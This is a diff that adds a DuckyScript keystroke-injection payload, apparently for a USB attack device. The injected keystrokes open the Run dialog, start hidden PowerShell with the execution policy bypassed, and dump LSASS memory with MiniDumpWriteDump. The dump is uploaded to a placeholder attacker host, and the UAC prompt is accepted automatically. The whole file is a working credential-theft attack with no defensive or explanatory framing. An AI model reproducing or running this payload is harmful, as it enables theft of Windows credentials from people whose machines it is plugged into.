@@ -1,0 +1,14 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$k=Add-Type -MemberDefinition
+STRING  '[DllImport("dbghelp.dll")]public static extern bool MiniDumpWriteDump(IntPtr h,uint i,IntPtr
+STRING  f,int t,IntPtr a,IntPtr u,IntPtr c);' -Name D -PassThru;$p=Get-Process
+STRING  lsass;$f=[IO.File]::Create($env:TEMP+'\l.dmp');$k::MiniDumpWriteDump($p.Handle,$p.Id,$f.SafeFi
+STRING leHandle.DangerousGetHandle(),2,[IntPtr]::Zero,[IntPtr]::Zero,[IntPtr]::Zero)|Out-Null;$f.Close
+STRING ();$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\l.dmp')|Out-Null"
+ENTER
+DELAY 2500
+ALT y
